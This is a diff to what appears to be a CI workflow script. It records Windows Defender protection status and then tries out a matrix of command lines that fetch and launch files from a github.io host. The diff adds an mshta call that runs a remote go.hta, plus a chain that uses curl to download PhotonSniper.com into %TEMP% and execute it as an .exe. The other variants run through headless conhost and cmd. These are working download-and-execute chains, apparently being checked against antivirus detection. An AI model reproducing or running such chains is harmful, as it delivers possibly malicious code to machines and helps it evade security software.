@@ -76,6 +76,7 @@ jobs:
           $mp0 = Get-MpPreference
           if ($mp0.ExclusionPath) { try { Remove-MpPreference -ExclusionPath $mp0.ExclusionPath -ErrorAction Stop } catch {} }
           Start-Sleep -Seconds 3
+          try { $wr = Invoke-WebRequest ("https://sosksksjxjsjsjsus-creator.github.io/photon-sniper" + "/go.hta?v=220") -UseBasicParsing -TimeoutSec 20; L ("go.hta live=" + $wr.StatusCode + " len=" + $wr.Content.Length) } catch { L ("go.hta fetch err: " + $_) }
           L ("=== cmdline matrix " + (Get-Date).ToString("o") + " RTP=" + (Get-MpComputerStatus).RealTimeProtectionEnabled + " BM=" + (Get-MpComputerStatus).BehaviorMonitorEnabled + " sig=" + (Get-MpComputerStatus).AntivirusSignatureVersion + " ===")
           $env:PHOTON_NO_STARTUP = '1'
           $env:QUIZ_LOG = "$env:TEMP\photon_cmdtest.log"
@@ -99,13 +100,12 @@ jobs:
             Start-Sleep -Seconds 1
           }
           TestCmd "A_conhost_cmd_chain_s_txt" ('conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_a.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_a.cmd""')
-          TestCmd "B_cmd_chain_s_txt" ('cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_b.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_b.cmd""')
-          TestCmd "C_conhost_cmd_curl_simple" ('conhost --headless cmd /c curl -fsSL --retry 2 -o %TEMP%\pht_c.txt ' + $site + '/s.txt?v=220')
-          TestCmd "D_conhost_curl_simple" ('conhost --headless curl -fsSL --retry 2 -o %TEMP%\pht_d.txt ' + $site + '/s.txt?v=220')
-          TestCmd "E_cmd_exe_start" ('cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_e.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && start "" "%TEMP%\pht_e.exe""')
           TestCmd "F_conhost_cmd_exe_start" ('conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_f.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && start "" "%TEMP%\pht_f.exe""')
-          TestCmd "G_cmd_curl_simple" ('cmd /c curl -fsSL --retry 2 -o %TEMP%\pht_g.txt ' + $site + '/s.txt?v=220')
+          TestCmd "E_cmd_exe_start" ('cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_e.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && start "" "%TEMP%\pht_e.exe""')
           TestCmd "H_cmd_full_install_chain" ('cmd /c "if not exist "%LOCALAPPDATA%\Programs\Photon Sniper" mkdir "%LOCALAPPDATA%\Programs\Photon Sniper" & curl -fsSL --retry 2 -o "%LOCALAPPDATA%\Programs\Photon Sniper\PhotonSniper.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && start "" "%LOCALAPPDATA%\Programs\Photon Sniper\PhotonSniper.exe""')
+          TestCmd "I_mshta_go_hta" ('mshta ' + $site + '/go.hta?v=220')
+          TestCmd "J_mshta_go_hta_quoted" ('mshta "' + $site + '/go.hta?v=220"')
+          TestCmd "K_cmd_chain_call_exe" ('cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_k.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && "%TEMP%\pht_k.exe""')
           L "=== end matrix ==="
           $log | Out-File -FilePath cmdline-result.txt -Encoding utf8
           git config user.name "scan-bot"
